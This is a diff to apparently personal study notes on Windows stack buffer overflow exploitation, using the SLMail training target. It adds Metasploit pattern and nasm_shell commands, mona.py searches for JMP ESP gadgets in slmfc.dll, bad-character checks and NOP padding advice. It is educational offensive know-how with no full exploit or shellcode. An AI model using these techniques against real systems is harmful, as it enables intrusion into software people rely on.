@@ -10,7 +10,18 @@ This will usually result in a Denial of Service, but will give an indication tha
 
 To move forward, we need to know the offset between the beginning of our overflowing variable and the Saved Return Pointer. Update the exploit with a payload using Metasploit's `pattern_create.rb` then find the offset using `pattern_offset.rb`.
 
-Update the exploit and test ad record the offset.
+```
+/usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l LENGTH
+/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -q PATTERN
+```
+
+Alternatively, you can send the pattern and then use the following `mona.py` command to find the pattern offsets in memory.
+
+```
+!mona findmsp
+```
+
+Update the exploit and test and record the offset.
 
 ### 3. Confirm offsets, control EIP
 
@@ -34,6 +45,15 @@ Common bad characters include:
 \x0A    - The new-line character '\n'.
 ```
 
+**Note:** Since Immunity arranges the memory dump in sets of 8 bytes, and there are 16 headecimal characters, it's pretty easy to see where something goes out of whack by running your eye down the final byte of each row of the mempry dump. Eg. you may see:
+
+```hex
+12
+1A
+22
+2A
+```
+
 ### 5. RET to JMP ESP
 
 We can now controll the EIP. We could put our shellcode in memory and directly reference the address from the EIP; however, the location of the shellcode is bound to change with each invocation of the program. Instead, let's find a statically addressed JMP ESP, reference that in our overwritten SRP, and use that to bounce to the shell code we'll place at ESP.
@@ -42,6 +62,26 @@ Using `mona.py`, we'll find a JMP ESP that does not contain any of our bad chara
 
 ```
 !mona jmp -r esp -cpb "\x00\x0A"
+```
+
+If this approach returns no results, we can try again. First, we search the available modules and choose one where `rebase, safeSEH, ASLR and NXCompat` are false. This is so we can get an address which is reliably in the same place each time the program is executed.
+
+```
+!mona modules
+```
+
+Next, we use another Metasploit script to generate the op codes for the operation we're looking for (`JMP ESP`).
+
+```
+/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb
+nasm > jmp esp
+00000000    FFE4   JMP ESP
+```
+
+Finally, we can search the module for these bytes. Make sure you use an address that does not contain any bad characters.
+
+```text
+!mona -s "\xFF\xE4" -m slmfc.dll
 ```
 
 Armed with JMP ESP addresses, update the exploit code to replace the SRP with one of the addresses.
@@ -61,6 +101,8 @@ metasm > sub esp,0x10
 ```
 
 **Note:** Make sure the ESP is moved up in amultiples of 4 bytes to avoid causing the process to fail.
+
+Alternatively, we can ad a few NOPs (`\x90`) between the SRP and the shellcode to provide some padding.
 
 ### 7. Exploit
 
@@ -104,6 +146,15 @@ After a function has completed execution, execution must return to the instructi
 2. POP EBP - Restore the saved EBP value back into the EBP register.
 3. RET - Return to the Saved Return Pointer.
 
+## Gadgets
+
+```txt
+jmp esp
+
+push esp
+retn
+```
+
 ## Tools
 
 ```text
@@ -136,6 +187,10 @@ Ctrl +  F9  - Run to next return
 Alt  +  B   - Breakpoints Window
 Alt  +  C   - CPU Window
 ```
+
+### Tips
+
+1. If you can't see background processes (Looking at you SLMail) in Immunity, try running Immunity as Administrator.
 
 ## Mitigations
 
